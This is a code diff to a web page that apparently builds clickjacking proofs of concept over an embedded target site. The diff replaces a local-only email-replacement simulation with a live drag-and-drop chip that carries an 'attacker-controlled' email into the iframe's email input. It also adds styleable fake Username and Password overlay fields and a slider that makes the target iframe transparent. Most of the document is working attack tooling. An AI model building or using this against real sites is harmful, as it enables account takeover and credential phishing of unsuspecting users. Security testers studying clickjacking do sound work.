@@ -70,15 +70,22 @@
     touch-action: none; user-select: none; box-shadow: 0 3px 12px rgba(0,0,0,.16);
     border: 1px solid rgba(255,255,255,.5);
   }
+  .overlay.field-overlay { display:flex;align-items:center;gap:4px;padding:3px;cursor:default;user-select:auto; }
+  .overlay.field-overlay input { width:100%;height:100%;border:0;border-radius:inherit;padding:5px 8px;background:transparent;color:inherit;font:inherit;min-width:0; }
+  .field-handle {flex:0 0 15px;cursor:grab;user-select:none;touch-action:none;font-size:14px;}
+  .style-editor input[type=color] {width:100%;height:35px;}
+  .style-editor output {float:right;font-weight:500;}
   .overlay.dragging { outline: 2px dashed var(--accent); }
   .payload-overlay {
     position: absolute; z-index: 6; left: 36px; top: 120px;
-    min-width: 210px; padding: 11px 13px; border-radius: 9px;
-    border: 1px dashed rgba(91,91,214,.9); background: rgba(91,91,214,.16);
-    color: #24245c; font: 600 13px ui-monospace, SFMono-Regular, Menlo, monospace;
-    cursor: move; touch-action: none; user-select: none;
+    min-width: 120px; padding: 12px 18px; border-radius: 10px;
+    border: 1px solid #4848b8; background: #5b5bd6;
+    color: #fff; font: 700 14px Inter, ui-sans-serif, system-ui, sans-serif;
+    letter-spacing: .2px; cursor: grab; user-select: none;
+    box-shadow: 0 5px 16px rgba(30,30,80,.22);
   }
-  .payload-overlay.dragging { outline: 2px dashed var(--accent); }
+  .payload-overlay:active { cursor: grabbing; }
+  .payload-overlay.dragging { outline: 2px dashed #fff; }
   .side { position: sticky; top: 18px; }
   .side h2 { margin-bottom: 12px; }
   .overlay-list { display: grid; gap: 8px; }
@@ -143,9 +150,9 @@
     <aside class="panel side">
       <h2>Overlay controls</h2>
       <div class="overlay-list">
-        <button data-overlay="Continue">＋ Add “Continue” button</button>
+        <button data-overlay="Username">＋ Add “Username” field</button>
         <button data-overlay="Sign in">＋ Add “Sign in” button</button>
-        <button data-overlay="Confirm">＋ Add “Confirm” button</button>
+        <button data-overlay="Password">＋ Add “Password” field</button>
         <button data-overlay="Custom action">＋ Add custom button</button>
       </div>
       <div class="divider" style="height:1px;background:var(--line);margin:18px 0"></div>
@@ -153,21 +160,31 @@
       <label class="control-label" for="payloadText">Attacker-controlled email value</label>
       <input id="payloadText" type="text" value="oliver.wen@bytes.co.uk"
         style="width:100%;border:1px solid var(--line);border-radius:10px;padding:10px 11px;font:13px inherit">
-      <button id="addPayload" style="width:100%;margin-top:9px">＋ Add draggable email payload</button>
-      <label class="control-label" for="payloadOpacity">Payload visibility <span id="payloadOpacityValue">15%</span></label>
-      <input id="payloadOpacity" type="range" min="0" max="100" value="15">
-      <div class="small-note">At 0%, the payload is visually hidden but remains a draggable overlay. It does not alter fields inside the target iframe.</div>
-      <label class="control-label" for="demoEmail">Local profile-field simulation</label>
-      <input id="demoEmail" type="email" value="customer@example.com"
-        style="width:100%;border:1px solid var(--line);border-radius:10px;padding:10px 11px;font:13px inherit">
-      <button id="simulateReplace" style="width:100%;margin-top:9px">Simulate email replacement</button>
-      <div class="small-note" id="simulationStatus" aria-live="polite">Simulation only — this field is local to this PoC.</div>
+      <button id="addPayload" style="width:100%;margin-top:9px">＋ Add “Drag Me” payload</button>
+      <label class="control-label" for="payloadOpacity">Chip visibility <span id="payloadOpacityValue">100%</span></label>
+      <input id="payloadOpacity" type="range" min="0" max="100" value="100">
+      <div class="small-note" id="payloadHelp">Drag the “Drag Me” chip and drop it directly onto the target email input. Its drag text is the email value above.</div>
       <label class="control-label" for="opacity">Overlay opacity <span id="opacityValue">90%</span></label>
       <input id="opacity" type="range" min="10" max="100" value="90">
       <label class="control-label" for="buttonColor">Overlay colour</label>
       <input id="buttonColor" type="color" value="#5b5bd6" style="width:100%;height:38px;border:0;background:transparent">
+      <label class="control-label" for="iframeOpacity">Iframe opacity <span id="iframeOpacityValue">100%</span></label>
+      <input id="iframeOpacity" type="range" min="0" max="100" step="1" value="100" aria-label="Iframe opacity">
+      <div class="small-note">Controls only the iframe's transparency, independently of overlay opacity.</div>
+      <div class="divider" style="height:1px;background:var(--line);margin:18px 0"></div>
+      <div class="style-editor"><h2>Selected element CSS</h2>
+        <div class="small-note">Click an overlay to edit it. Drag input fields using their handle. Each overlay retains its own settings.</div>
+        <label class="control-label" for="elementWidth">Width <output id="elementWidthValue">220px</output></label><input id="elementWidth" type="range" min="70" max="550" value="220">
+        <label class="control-label" for="elementHeight">Height <output id="elementHeightValue">42px</output></label><input id="elementHeight" type="range" min="24" max="160" value="42">
+        <label class="control-label" for="elementRadius">Border radius <output id="elementRadiusValue">8px</output></label><input id="elementRadius" type="range" min="0" max="50" value="8">
+        <label class="control-label" for="elementFont">Font size <output id="elementFontValue">14px</output></label><input id="elementFont" type="range" min="10" max="30" value="14">
+        <label class="control-label" for="elementBg">Background colour</label><input id="elementBg" type="color" value="#ffffff">
+        <label class="control-label" for="elementFg">Text colour</label><input id="elementFg" type="color" value="#182230">
+        <label class="control-label" for="elementBorder">Border colour</label><input id="elementBorder" type="color" value="#94a3b8">
+        <div id="elementStyleStatus" class="small-note" aria-live="polite">Select an overlay to adjust its appearance.</div>
+      </div>
       <button id="clearOverlays" style="width:100%;margin-top:16px">Clear overlays</button>
-      <div class="small-note">Drag added buttons anywhere over the preview. Select a button and press Delete or Backspace to remove it.</div>
+      <div class="small-note">Drag overlays anywhere over the preview. Select one to edit its CSS, or press Delete to remove it. Input fields are local demos and do not submit credentials.</div>
       <div class="warning">
         <strong>Embedding check limitation</strong><br>
         Cross-origin browser protections prevent this page from reliably reading whether the target rendered or was blocked. A load event alone is not proof of successful embedding.
@@ -188,6 +205,12 @@
   const opacity = document.getElementById('opacity');
   const opacityValue = document.getElementById('opacityValue');
   const buttonColor = document.getElementById('buttonColor');
+  const iframeOpacity = document.getElementById('iframeOpacity');
+  const iframeOpacityValue = document.getElementById('iframeOpacityValue');
+  iframeOpacity.addEventListener('input', () => {
+    targetFrame.style.opacity = String(Number(iframeOpacity.value) / 100);
+    iframeOpacityValue.textContent = iframeOpacity.value + '%';
+  });
   let loadTimer = null;
   let loadedUrl = '';
   let selectedOverlay = null;
@@ -255,18 +278,58 @@
     });
   });
 
+  const propertyMap = {elementWidth:['width','px'],elementHeight:['height','px'],elementRadius:['borderRadius','px'],elementFont:['fontSize','px'],elementBg:['backgroundColor',''],elementFg:['color',''],elementBorder:['borderColor','']};
+  const styleInputs = Object.keys(propertyMap);
+  function syncStyleEditor() {
+    const disabled = !selectedOverlay;
+    styleInputs.forEach(id => {
+      const input = document.getElementById(id);
+      input.disabled = disabled;
+      if (!disabled) {
+        const [prop,unit] = propertyMap[id];
+        const value = selectedOverlay.dataset[id];
+        input.value = value;
+        const output = document.getElementById(id+'Value');
+        if (output) output.textContent = value + unit;
+      }
+    });
+    document.getElementById('elementStyleStatus').textContent = disabled ? 'Select an overlay to adjust its appearance.' : 'Editing '+selectedOverlay.dataset.label+'.';
+  }
+  styleInputs.forEach(id => document.getElementById(id).addEventListener('input', e => {
+    if (!selectedOverlay) return;
+    const [prop,unit] = propertyMap[id];
+    selectedOverlay.dataset[id] = e.target.value;
+    selectedOverlay.style[prop] = e.target.value + unit;
+    const output = document.getElementById(id+'Value');
+    if (output) output.textContent = e.target.value + unit;
+  }));
+
   function addOverlay(label) {
-    const el = document.createElement('button');
-    el.className = 'overlay';
-    el.type = 'button';
-    el.textContent = label;
+    const isField = label === 'Username' || label === 'Password';
+    const el = document.createElement(isField ? 'div' : 'button');
+    el.className = 'overlay' + (isField ? ' field-overlay' : '');
+    el.dataset.label = label;
+    if (isField) {
+      const handle = document.createElement('span');
+      handle.className = 'field-handle';
+      handle.textContent = '⋮';
+      handle.title = 'Drag field';
+      const input = document.createElement('input');
+      input.type = label === 'Password' ? 'password' : 'text';
+      input.placeholder = label;
+      input.autocomplete = 'off';
+      input.setAttribute('aria-label', label+' demo field');
+      el.append(handle,input);
+    } else { el.type = 'button'; el.textContent = label; }
     el.dataset.overlayId = String(++overlayCount);
-    el.style.background = buttonColor.value;
-    el.style.color = '#fff';
+    const defaults = {elementWidth:isField?'220':'140',elementHeight:'42',elementRadius:'8',elementFont:'14',elementBg:isField?'#ffffff':buttonColor.value,elementFg:isField?'#182230':'#ffffff',elementBorder:isField?'#94a3b8':'#ffffff'};
+    for (const [id,value] of Object.entries(defaults)) {
+      el.dataset[id]=value;
+      const [prop,unit]=propertyMap[id];el.style[prop]=value+unit;
+    }
     el.style.opacity = String(Number(opacity.value) / 100);
     el.style.left = (24 + (overlayCount % 4) * 18) + 'px';
     el.style.top = (24 + (overlayCount % 5) * 18) + 'px';
-    el.setAttribute('aria-label', label + ' overlay; draggable');
     viewport.appendChild(el);
     makeDraggable(el);
     selectOverlay(el);
@@ -275,12 +338,14 @@
   function selectOverlay(el) {
     if (selectedOverlay) selectedOverlay.style.outline = '';
     selectedOverlay = el;
-    if (el) el.style.outline = '2px dashed #fff';
+    if (el) el.style.outline = '2px dashed #5b5bd6';
+    syncStyleEditor();
   }
 
   function makeDraggable(el) {
     let startX, startY, initialLeft, initialTop;
     el.addEventListener('pointerdown', e => {
+      if (el.classList.contains('field-overlay') && !e.target.closest('.field-handle')) { selectOverlay(el); return; }
       e.preventDefault();
       selectOverlay(el);
       el.classList.add('dragging');
@@ -310,11 +375,13 @@
     document.querySelectorAll('.overlay').forEach(el => el.style.opacity = String(Number(opacity.value) / 100));
   });
   buttonColor.addEventListener('input', () => {
-    document.querySelectorAll('.overlay').forEach(el => el.style.background = buttonColor.value);
+    document.querySelectorAll('.overlay:not(.field-overlay)').forEach(el => { el.style.background = buttonColor.value; el.dataset.elementBg = buttonColor.value; });
+    syncStyleEditor();
   });
   document.getElementById('clearOverlays').addEventListener('click', () => {
-    document.querySelectorAll('.overlay').forEach(el => el.remove());
+    document.querySelectorAll('.overlay, .payload-overlay').forEach(el => el.remove());
     selectOverlay(null);
+    selectedPayload = null;
   });
   document.addEventListener('keydown', e => {
     if ((e.key === 'Delete' || e.key === 'Backspace') && selectedOverlay && !['INPUT','TEXTAREA'].includes(document.activeElement.tagName)) {
@@ -325,54 +392,61 @@
   const payloadInput = document.getElementById('payloadText');
   const payloadOpacity = document.getElementById('payloadOpacity');
   const payloadOpacityValue = document.getElementById('payloadOpacityValue');
+  const payloadHelp = document.getElementById('payloadHelp');
   let selectedPayload = null;
 
   function addPayloadOverlay() {
     const value = payloadInput.value.trim();
     if (!value) {
-      document.getElementById('simulationStatus').textContent = 'Enter an email value before adding the payload.';
+      payloadHelp.textContent = 'Enter an email address before adding the Drag Me chip.';
       payloadInput.focus();
       return;
     }
     const el = document.createElement('div');
     el.className = 'payload-overlay';
-    el.textContent = value;
+    el.textContent = 'Drag Me';
+    el.draggable = true;
     el.dataset.payload = 'true';
     el.style.opacity = String(Number(payloadOpacity.value) / 100);
-    el.setAttribute('role', 'img');
-    el.setAttribute('aria-label', 'Draggable email payload overlay');
-    viewport.appendChild(el);
-    makePayloadDraggable(el);
-    selectedPayload = el;
-    document.getElementById('simulationStatus').textContent =
-      'Payload overlay added. Drag it to position it over the profile area in the preview.';
-  }
+    el.setAttribute('role', 'button');
+    el.setAttribute('tabindex', '0');
+    el.setAttribute('aria-label', 'Drag Me. Carries the configured plain-text email value.');
 
-  function makePayloadDraggable(el) {
-    let startX, startY, initialLeft, initialTop;
-    el.addEventListener('pointerdown', e => {
-      e.preventDefault();
-      e.stopPropagation();
+    // Use the browser's native HTML drag-and-drop data channel. This does not
+    // inspect or script the iframe; the user must drop onto a text-accepting field.
+    el.addEventListener('dragstart', event => {
+      const email = payloadInput.value.trim();
+      if (!email || !event.dataTransfer) {
+        event.preventDefault();
+        payloadHelp.textContent = 'Set an email address before dragging the chip.';
+        return;
+      }
+      event.dataTransfer.setData('text/plain', email);
+      event.dataTransfer.effectAllowed = 'copy';
+      el.classList.add('dragging');
+      payloadHelp.textContent = 'Dragging plain text: ' + email + '. Drop it on the target email input.';
+    });
+    el.addEventListener('dragend', () => {
+      el.classList.remove('dragging');
+      payloadHelp.textContent = 'Drag Me carries the current email value. Check the target field after dropping; browser and input behaviour determine whether the text is inserted or replaces a selection.';
+    });
+    el.addEventListener('click', () => {
       if (selectedPayload) selectedPayload.style.outline = '';
       selectedPayload = el;
-      el.classList.add('dragging');
-      startX = e.clientX; startY = e.clientY;
-      initialLeft = el.offsetLeft; initialTop = el.offsetTop;
-      el.setPointerCapture(e.pointerId);
+      el.style.outline = '2px dashed #fff';
     });
-    el.addEventListener('pointermove', e => {
-      if (!el.classList.contains('dragging')) return;
-      const maxX = Math.max(0, viewport.clientWidth - el.offsetWidth);
-      const maxY = Math.max(0, viewport.clientHeight - el.offsetHeight);
-      el.style.left = Math.max(0, Math.min(maxX, initialLeft + e.clientX - startX)) + 'px';
-      el.style.top = Math.max(0, Math.min(maxY, initialTop + e.clientY - startY)) + 'px';
-    });
-    const stop = () => el.classList.remove('dragging');
-    el.addEventListener('pointerup', stop);
-    el.addEventListener('pointercancel', stop);
+    el.style.left = (36 + (document.querySelectorAll('.payload-overlay').length % 4) * 18) + 'px';
+    el.style.top = (120 + (document.querySelectorAll('.payload-overlay').length % 4) * 18) + 'px';
+    viewport.appendChild(el);
+    if (selectedPayload) selectedPayload.style.outline = '';
+    selectedPayload = el;
+    payloadHelp.textContent = 'Drag Me chip added. Drag it from the preview and drop it on the email input inside the iframe.';
   }
 
   document.getElementById('addPayload').addEventListener('click', addPayloadOverlay);
+  payloadInput.addEventListener('input', () => {
+    payloadHelp.textContent = 'New chips will carry: ' + (payloadInput.value.trim() || '(empty value)') + '. Existing chips also use the current value when dragged.';
+  });
   payloadOpacity.addEventListener('input', () => {
     const value = Number(payloadOpacity.value);
     payloadOpacityValue.textContent = value + '%';
@@ -381,20 +455,7 @@
     });
   });
 
-  document.getElementById('simulateReplace').addEventListener('click', () => {
-    const email = payloadInput.value.trim();
-    const demo = document.getElementById('demoEmail');
-    const message = document.getElementById('simulationStatus');
-    if (!email || !/^[^\\s@]+@[^\\s@]+\\.[^\\s@]+$/.test(email)) {
-      message.textContent = 'Enter a valid email address for the local simulation.';
-      return;
-    }
-    demo.value = email;
-    message.textContent = 'Simulation complete: the local demo profile field now contains ' + email +
-      '. The real application and iframe were not changed.';
-  });
-
-  // Keep payload overlays removable with the same keyboard shortcut.
+  // Allow removal of a selected payload chip with Delete / Backspace.
   document.addEventListener('keydown', e => {
     if ((e.key === 'Delete' || e.key === 'Backspace') && selectedPayload &&
         !['INPUT','TEXTAREA'].includes(document.activeElement.tagName)) {
